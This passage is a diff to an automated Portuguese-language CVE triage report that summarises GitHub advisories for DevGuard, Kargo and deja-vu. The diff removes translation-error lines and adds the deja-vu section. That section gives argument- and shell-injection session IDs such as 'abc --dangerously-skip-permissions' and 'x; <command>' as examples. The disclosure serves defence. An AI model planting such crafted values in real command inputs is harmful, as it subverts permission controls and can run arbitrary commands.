-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62678 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77562' rel='noopener noreferrer'>CVE-2026-77562 — DevGuard: Cross-tenant write to vulnerability events: missing object-level authorization on dependency-vuln event creation</a></h3><p><b>Publicação:</b> 10/12/2026 21:21</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
+  for (const id of W</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-62678 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77562' rel='noopener noreferrer'>CVE-2026-77562 — DevGuard: Cross-tenant write to vulnerability events: missing object-level authorization on dependency-vuln event creation</a></h3><p><b>Publicação:</b> 10/12/2026 21:21</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ### Impact
 
 The endpoint that creates vulnerability events (status changes and comments) does not
 verify that the targeted vulnerability belongs to the asset in the request path, and the
@@ -1442,8 +1670,7 @@ Fixed by commit: https://github.com/l3montree-dev/devguard/commit/b52a8dd142c5a2
 
  ### Credit
 
-A huge thank you to [Laokoon Security](https://laokoon-security.com/) for finding and responsibly reporting this vulnerability as part of a joint penetration test!</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77562 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77623' rel='noopener noreferrer'>CVE-2026-77623 — Kargo: Missing Authorization Vulnerability in Generic Resource Creation API Endpoints</a></h3><p><b>Publicação:</b> 10/12/2026 21:24</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
+A huge thank you to [Laokoon Security](https://laokoon-security.com/) for finding and responsibly reporting this vulnerability as part of a joint penetration test!</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77562 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77623' rel='noopener noreferrer'>CVE-2026-77623 — Kargo: Missing Authorization Vulnerability in Generic Resource Creation API Endpoints</a></h3><p><b>Publicação:</b> 10/12/2026 21:24</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
 
 Kargo&#x27;s authorization model includes a `promote` verb -- a non-standard Kubernetes [&quot;dolphin verb&quot;](https://www.aquasec.com/blog/kubernetes-verbs/) -- that controls which `Stage`s a user may promote `Freight` to. It exists to grant promotion access on a per-`Stage` basis: standard `create` permission on `Promotion` resources is namespace- (Project-) wide, so the `promote` verb is what distinguishes, for example, a user who may promote to `test` from one who may also promote to `prod`.
 
@@ -1504,8 +1731,7 @@ The attack does not provide any mechanism to degrade the availability of downstr
 
 ## Mitigating Factors
 
-- The</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77623 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77624' rel='noopener noreferrer'>CVE-2026-77624 — Kargo: Privilege escalation via Generic Resource Creation API Endpoints</a></h3><p><b>Publicação:</b> 10/12/2026 21:25</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
+- The</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77623 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-77624' rel='noopener noreferrer'>CVE-2026-77624 — Kargo: Privilege escalation via Generic Resource Creation API Endpoints</a></h3><p><b>Publicação:</b> 10/12/2026 21:25</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> CRITICAL</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
 
 GHSA-wp4p-hr79-q4g8 fixed a privilege-escalation flaw in Kargo&#x27;s project-scoped RBAC API by adding a per-request check that verifies a requester already holds every permission they confer. That check lives in Kargo&#x27;s dedicated Role-management layer. It is **not** reached by Kargo&#x27;s generic resource endpoints -- `POST`/`PUT /v1beta1/resources` (backing `kargo create -f` and `kargo apply -f`) and their legacy gRPC equivalents -- which create and update raw Kubernetes RBAC resources directly.
 
@@ -1531,5 +1757,62 @@ The generic endpoints are also not confined to the project-scoped synthetic-role
 
 An attacker who already holds a limited, Project-scoped RBAC-management permission (e.g., permission to edit Roles, RoleBindings, or ServiceAccounts), but who does **not** hold, for example, access to Secrets, can escalate to the permissions the Kargo API server holds in that Project namespace. This includes reading Project Secrets and credentials and obtaining Project-administrator privileges. Because Kargo Secrets commonly hold credentials to external systems (Git repositories, container and Helm registries), the impact can extend to those systems.
 
-The project-scoped vectors are bounded to the Project in which the attacker holds RBAC-management delegation, and do not by themselves grant cross-Project access. However, because the generic endpoints also create cluster-scoped `ClusterRole` and `ClusterRoleBinding` resources, a principal who holds permission to crea</p><p><b>Status da tradução:</b> Pendente — original preservado (HTTP 410: {&quot;type&quot;:&quot;about:blank&quot;,&quot;title&quot;:&quot;Gone&quot;,&quot;status&quot;:410,&quot;detail&quot;:&quot;The model &#x27;nvidia/nemotron-3-nano-30b-a3b&#x27; has reached its end of life on 2026-09-01T09:00:00Z and is no longer available.&quot;}
-)</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77624 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><h2>Estado das fontes</h2><ul><li><b>CISA KEV:</b> OK — 0 registros na janela de 24h</li><li><b>NVD:</b> OK — 11 registros via NVD Recent Feed</li><li><b>GitHub Security Advisories:</b> OK — 30 registros na janela de 24h</li></ul><p style='font-size:12px;color:#687386'>Triagem automatizada. Uma CVE não comprova que o ambiente esteja vulnerável. Confirme produto, versão, configuração e exposição antes de agir.</p></main></body></html>
+The project-scoped vectors are bounded to the Project in which the attacker holds RBAC-management delegation, and do not by themselves grant cross-Project access. However, because the generic endpoints also create cluster-scoped `ClusterRole` and `ClusterRoleBinding` resources, a principal who holds permission to crea</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-77624 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3><a href='https://nvd.nist.gov/vuln/detail/CVE-2026-85991' rel='noopener noreferrer'>CVE-2026-85991 — deja-vu: Agent config backups can expose credentials and crafted session IDs can alter resume commands</a></h3><p><b>Publicação:</b> 11/12/2026 14:49</p><p><b>Fonte(s):</b> GitHub Security Advisories</p><p><b>Severidade:</b> MEDIUM</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões afetadas na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Descrição:</b> ## Summary
+
+Two security weaknesses were found while reviewing deja-vu&#x27;s trust boundaries around agent-config installation and session resume. Both are present in the current v0.12.0 release and in `main` at `0134378914a99f989f14ed8089fa88cc075e4663` (2026-07-18).
+
+1. `deja install` creates long-lived `.bak` copies of agent configuration files with mode `0644`, and creates new agent config files with mode `0644`. These files can contain API keys in existing `mcpServers.*.env` blocks, exposing credentials to other local users on multi-user systems.
+2. `deja resume` builds commands from session IDs read from transcript files or SQLite stores without validating the ID. A crafted ID can inject extra arguments into the harness under `--exec`, or shell syntax into the command printed for the user to paste.
+
+## Finding 1: owner-readable agent configs copied or created as `0644`
+
+**Affected code:** `cmd/deja/install.go`, functions `backupOnce` and `writeIfChanged`.
+
+`backupOnce` reads the existing config and writes `&lt;path&gt;.bak` with `os.WriteFile(..., 0o644)`. Agent configurations edited by deja include `~/.claude.json`, `~/.claude/settings.json`, `~/.cursor/mcp.json`, Gemini/Qwen settings, and Codex/Grok TOML. Users commonly place third-party MCP credentials in `mcpServers.*.env` within these files.
+
+On a multi-user Unix host, running `deja install` therefore produces a world-readable, persistent copy of a possibly-`0600` credentials-bearing config. The backup can remain after credentials are rotated or removed from the live file. `writeIfChanged(..., 0o644)` also creates a new config as world-readable. Existing live files are not downgraded because `os.WriteFile` applies the supplied mode only when creating the file.
+
+### Reproduction
+
+```sh
+mkdir -p &quot;$HOME/.claude&quot;
+printf &#x27;%s\n&#x27; &#x27;{&quot;mcpServers&quot;:{&quot;example&quot;:{&quot;env&quot;:{&quot;API_KEY&quot;:&quot;example-secret-value&quot;}}}}&#x27; &gt; &quot;$HOME/.claude.json&quot;
+chmod 600 &quot;$HOME/.claude.json&quot;
+deja install claude-code
+stat -c &#x27;%a %n&#x27; &quot;$HOME/.claude.json&quot; &quot;$HOME/.claude.json.bak&quot;
+```
+
+On affected Unix versions, the backup reports `644`; a newly created target config also starts at `644` (subject to umask).
+
+### Proposed remediation
+
+- Always create `.bak` snapshots at `0600`, even if the source was looser.
+- Create new agent configs at `0600`.
+- Preserve the current mode of existing live configs (the current `os.WriteFile` behavior already does this).
+
+Prepared commit: `fix(install): create configs and .bak backups owner-only`.
+
+## Finding 2: transcript-controlled session IDs alter resume commands
+
+**Affected code:** `cmd/deja/resume.go`, functions `resumeCommand`, `runResume`, and `formatResumeCommand`.
+
+Session IDs originate in transcript files and SQLite databases written by other harnesses. `resumeCommand` concatenates `s.ID` directly into command strings. The `--exec` path then parses the resulting string with `strings.Fields`, so an ID such as:
+
+```text
+abc --dangerously-skip-permissions
+```
+
+becomes extra arguments to the harness process. In the non-exec path, the command is printed for copy/paste without quoting the ID, so an ID containing shell metacharacters such as `x; &lt;command&gt;` changes the pasted shell command. A leading-dash ID can also be parsed as a harness flag.
+
+### Preconditions and impact
+
+An attacker must be able to influence a discovered local session store (for example, through another compromised/local process, a malicious harness data source, or poisoned session metadata), and the user must invoke `deja resume` for that record. Imported deja sync records are already refused by resume, which limits—but does not remove—the local-store attack surface.
+
+The impact ranges from altering the security posture/options of the resumed harness to arbitrary command execution when a user pastes a generated command containing shell syntax.
+
+### Proposed remediation
+
+Validate session IDs before constructing any command. Every currently supported harness uses IDs compatible with:
+
+```regex
+^[A-Za-z0-9][A-Za-z0-9._-]</p><p><b>Correção/mitigação:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e confirmar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85991 em firewall, EDR, servidores e telemetria; correlacionar IPs, processos e contas.</p></section><h2>Estado das fontes</h2><ul><li><b>CISA KEV:</b> OK — 0 registros na janela de 24h</li><li><b>NVD:</b> OK — 0 registros via NVD Recent Feed</li><li><b>GitHub Security Advisories:</b> OK — 34 registros na janela de 24h</li></ul><p style='font-size:12px;color:#687386'>Triagem automatizada. Uma CVE não comprova que o ambiente esteja vulnerável. Confirme produto, versão, configuração e exposição antes de agir.</p></main></body></html>
